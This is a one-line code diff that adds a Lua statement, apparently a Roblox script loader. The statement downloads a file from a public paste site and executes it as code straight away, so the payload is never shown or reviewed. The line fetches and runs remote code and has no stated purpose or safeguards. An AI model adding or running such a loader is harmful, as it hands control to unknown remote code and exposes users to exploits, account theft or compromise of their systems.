@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://dpaste.com/5GT8JVSGH.txt", true))()
